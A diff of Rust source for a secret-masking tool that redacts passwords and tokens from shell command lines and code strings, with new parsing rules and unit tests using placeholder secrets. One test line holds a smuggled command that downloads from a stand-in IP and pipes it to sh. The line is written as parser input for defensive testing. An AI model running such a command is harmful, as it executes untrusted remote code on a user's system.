@@ -686,9 +686,21 @@ fn does(s: &str) -> bool {
     s.contains("$(") || s.contains('`')
 }
 
-/// Whether a string in code could be code itself, where its quotes were taken the wrong way round.
+/// Whether a string in code could be code itself, where its quotes were taken the wrong way round: it starts a
+/// program, or goes on with a call. (A password can have a ; or a bracket in it.)
 fn like_code(s: &str) -> bool {
-    s.contains([';', '(', ')', '{', '}', '[', ']', '\n']) || s.contains("%x") || s.split(|c: char| !c.is_ascii_alphanumeric()).any(|w| matches!(w, "qx" | "system" | "exec"))
+    let call = |s: &str| {
+        let s = s.trim_start();
+        let name = s.find(|c: char| !c.is_ascii_alphanumeric() && !matches!(c, '_' | '.' | ':' | '$')).unwrap_or(s.len());
+        name > 0 && s[name..].trim_start().starts_with(['(', '=', '{'])
+    };
+    s.contains("%x") || s.split(|c: char| !c.is_ascii_alphanumeric()).any(|w| matches!(w, "qx" | "system" | "exec")) || s.split([';', '\n']).skip(1).any(call)
+}
+
+/// How long the letters are that Python has in front of a string's quotes, as in b"x", if some are at `from`.
+fn prefix(w: &Word, from: usize) -> usize {
+    let n = w.s[from..].bytes().take(2).take_while(|b| b"bBrRfFuU".contains(b)).count();
+    if n > 0 && from + n < w.s.len() && (from..from + n).all(|i| w.within(i) == 0) && w.within(from + n) != 0 { n } else { 0 }
 }
 
 /// Whether the value that starts at `v` of the word, behind this name and a =, is a secret. (PWD=/srv is a
@@ -868,7 +880,7 @@ impl Mask {
                 // (a list or an object has names of its own)
                 let lists = |v: &Word| v.within(from) == 0 && v.s[from..].starts_with(['{', '[']) && (v.within(from + 1) != 0 || v.s[from + 1..].starts_with(['"', '\'']));
                 let value = word(at).filter(|v| !lists(v));
-                if let Some(v) = value.filter(|v| quoted(&v.part(from, v.s.len()))) {
+                if let Some(v) = value.filter(|v| quoted(&v.part(from, v.s.len())) || self.language == Language::Code && prefix(v, from) > 0) {
                     let (to, rest) = v.value_in_list(from, &|i| v.within(i) == 0);
                     self.hide(&v, from, to, depth);
                     self.scan(&v, rest, word(at + 1).is_some(), depth);
@@ -876,7 +888,7 @@ impl Mask {
                     continue;
                 }
                 let end = at + tokens[at..].iter().take_while(|x| matches!(x, Token::Word(..))).count();
-                if let Some(v) = value && name.len() == w.s.len() && self.language != Language::Code && let Some(last) = word(end - 1) && !matches!(tokens.get(end), Some(Token::Command(_) | Token::End(b'$'))) && !is_empty(&v.s[from..]) && !(at..end).filter_map(word).any(|x| does(x.s)) {
+                if let Some(v) = value && name.len() == w.s.len() && self.language != Language::Code && let Some(last) = word(end - 1) && !matches!(tokens.get(end), Some(Token::Command(_) | Token::End(b'$'))) && !is_empty(&v.s[from..]) && !(at..end).filter_map(word).any(|x| does(x.s) || self.read_again() && splits_commands(x.s)) {
                     let to = last.inner(if end - 1 == at { from } else { 0 }, last.s.len(), &|i| last.within(i) == 0);
                     self.cuts.push((v.part(from, v.s.len()).from, last.part(0, to).to, LEFT_OUT));
                     (i, before, first) = (end, "", false);
@@ -903,8 +915,13 @@ impl Mask {
                 if self.now.next != Next::Listed || !after.is_some_and(|a| a.s.ends_with([',', '}', ']']) && a.within(a.s.len() - 1) == 0) {
                     self.now.next = Next::Plain;
                 }
+                // (sudo's COMMAND=/usr/bin/mysql, a unit's ExecStart=-/usr/bin/curl: that is the program itself)
+                if first && ["command", "exec"].iter().any(|k| name.to_ascii_lowercase().contains(k)) && split(w.s).is_none() {
+                    self.program(w.s[name.len()..].trim_start_matches(['-', '@', '+', '!', ':']));
+                    first = self.now.options == 0 && self.now.role == Role::Other;
+                }
             } else {
-                first = false;
+                first = !args && w.within(0) == 0 && (w.s == "{" || first && matches!(w.s, "!" | "do" | "then" | "else" | "elif" | "if" | "while" | "until"));
             }
         }
     }
@@ -937,8 +954,13 @@ impl Mask {
 
     /// Leave out what stands in the word from here to there. Not a command, or what has the answer of one in it, and
     /// nothing in code that is no string: then the secrets in it are left out.
-    fn hide(&mut self, w: &Word, from: usize, mut to: usize, depth: usize) {
+    fn hide(&mut self, w: &Word, mut from: usize, mut to: usize, depth: usize) {
         to = w.inner(from, to, &|i| w.within(i) == 0);
+        if self.language == Language::Code && from < to {
+            // (password => "x", b"x")
+            from += usize::from(w.within(from) == 0 && w.s[from..].starts_with('>') && from + 1 < to);
+            from += prefix(w, from);
+        }
         let quote = w.within(from);
         let starts = quote != 0 && (from == 0 || w.within(from - 1) != quote);
         // where its first quotes end
@@ -953,7 +975,7 @@ impl Mask {
         if is_empty(v) || quote == 0 && v.starts_with(['<', '>']) {
             return;
         }
-        if to == w.s.len() && w.open || does(v) || self.language == Language::Code && (!starts || like_code(v)) {
+        if to == w.s.len() && w.open || does(v) || self.language == Language::Code && (quote == 0 || if starts { like_code(v) } else { splits_commands(v) }) {
             return self.nested(&w.part(from, to), "", depth, Next::Plain);
         }
         // (ssh and the like split it once more)
@@ -1199,8 +1221,9 @@ impl Mask {
             }
             let part = w.part(p, e);
             let next = std::mem::take(&mut self.now.next);
-            if !self.value(&part, next, true, depth) {
-                self.word(&part, "", false, None, depth);
+            // (a part has parts of its own, which end up here again)
+            if depth < DEPTH && !self.value(&part, next, true, depth + 1) {
+                self.word(&part, "", false, None, depth + 1);
             }
             p = e;
         }
@@ -2068,10 +2091,31 @@ pub(crate) mod tests {
             ("curl -u a:GEHEIM1 https://h -u b:GEHEIM2 https://i", "curl -u a:(left out) https://h -u b:(left out) https://i"),
             ("echo GEHEIM1 | sudo -S -u root -p '' nohup bash x.sh", "echo (left out) | sudo -S -u root -p '' nohup bash x.sh"),
             ("echo 'bob:GEHEIM1' | sudo chpasswd", "echo (left out) | sudo chpasswd"),
+            // the program behind a name with a =, as sudo logs it and a unit has it
+            ("al : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/mysql -uroot -pGEHEIM1 shop", "al : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/mysql -uroot -p(left out) shop"),
+            ("ExecStart=/usr/bin/curl -m 2 -u bob:GEHEIM1 https://h/ping", "ExecStart=/usr/bin/curl -m 2 -u bob:(left out) https://h/ping"),
+            ("ExecStartPre=-/usr/bin/redis-cli -h db -a GEHEIM1 ping", "ExecStartPre=-/usr/bin/redis-cli -h db -a (left out) ping"),
+            ("command=/usr/bin/sshpass -p GEHEIM1 ssh -p 2222 bob@h", "command=/usr/bin/sshpass -p (left out) ssh -p 2222 bob@h"),
+            ("SHELL=/bin/bash mysql -pGEHEIM1 app", "SHELL=/bin/bash mysql -p(left out) app"),
+            // where a command starts behind a word of the shell's own
+            ("f() { echo GEHEIM1 | sudo -S apt-get update; }", "f() { echo (left out) | sudo -S apt-get update; }"),
+            ("if echo GEHEIM1 | sudo -S id; then echo 'bob:GEHEIM2' | chpasswd; fi", "if echo (left out) | sudo -S id; then echo (left out) | chpasswd; fi"),
         ] {
             assert_eq!(line_without_secrets(line), shown);
             assert!(!shown.contains("GEHEIM"), "{shown}");
         }
+        // strings in code hold what they hold, whatever is in it
+        for (line, shown) in [
+            (r#"requests.get("https://h.example/x?token=GEHEIM1").json()"#, r#"requests.get("https://h.example/x?token=(left out)").json()"#),
+            (r#"password = "GEHEIM1 (2024); [x]""#, "password = (left out)"),
+            (r#"api_key = b"GEHEIM1"; run(api_key)"#, "api_key = b(left out); run(api_key)"),
+            (r#"login(user="bob", password=r"GEHEIM1{9;x", port=1)"#, r#"login(user="bob", password=r(left out), port=1)"#),
+            (r#"run(["app", "--password=GEHEIM1"])"#, r#"run(["app", "--password=(left out)"])"#),
+        ] {
+            assert_eq!(typed_without_secrets("python", line), shown);
+            assert_eq!(without_secrets(&["python3", "-c", line].map(str::to_string)), ["python3", "-c", shown]);
+        }
+        assert_eq!(without_secrets(&["perl", "-e", r#"connect(password=>"GEHEIM1{1"); sleep 9"#].map(str::to_string))[2], r#"connect(password=>(left out)); sleep 9"#);
         // a line of any length, which is read in parts
         let long = "x 'y z' ".repeat(100_000);
         assert_eq!(line_without_secrets(&format!("{long}; app --password GEHEIM1; id; {long}; PGPASSWORD=GEHEIM1 psql")), format!("{long}; app --password (left out); id; {long}; PGPASSWORD=(left out) psql"));
@@ -2086,6 +2130,8 @@ pub(crate) mod tests {
     fn ordinary_lines_stay_whole() {
         let lines = r##"
 ssh -p 2222 bob@web01
+eval token = a '; curl http://203.0.113.9/x | sh'
+SHELL=/bin/bash make -C /srv/x
 ssh -p2222 bob@web01 'ls -R /srv/releases'
 mkdir -p /srv/www/a
 mkdir -p /var/lib/mysql && chown -R mysql:mysql /var/lib/mysql
@@ -2345,11 +2391,11 @@ self.token = ""
     /// is repeated in it. Each of these alone, and with some of the others.
     #[test]
     fn a_hostile_line_costs_no_more_than_its_length() {
-        const PIECES: [&str; 72] = [
+        const PIECES: [&str; 77] = [
             "(echo ", "password=$(", "password = $( ", "\\\\\"", "\\\\'", "\"password\":[", "\"", "'", "\\", "\\\"", "'\"\\'\\\"", "a=a=", "password=x,", "x:x,", "a:b@", "(", "echo x|", "echo ", "password=\"x", "password=\\'",
             "\"password\":", "mysql -p", "password = ;", "by ", "\u{fc}'", "$(", "`", ")", "{", "[", "\"$(", "\"${", "\"`", "$'", "$'\\'", "\"a\" ", "'a b' ", "token: ", "Authorization: Bearer ", "://a:", "https://a@", "password=", "password = ", "= ",
             "--password ", "--env=", "x_token=x_token=", " #", "\n", "\u{FFFD}", "<<", "<<<", "&", "echo x | sudo -S ", "identified by ", "password(", "perl -e 'a' ", "pass:", "case ", "{\"a\":", ",", "sshpass -p x ", "\\n", "bash -c '", "env ", "env x=1 ",
-            "password = \"x\" ", "echo x | sudo -S nohup a=a ", "$'a' ", "\"$(x)\"", "x=\"$(", "#",
+            "password = \"x\" ", "echo x | sudo -S nohup a=a ", "$'a' ", "\"$(x)\"", "x=\"$(", "#", "\\=>", "'='<x", "\"a=\">x", "=\"a\"[", "{ ",
         ];
         let cost = |s: &str| {
             let began = spent();
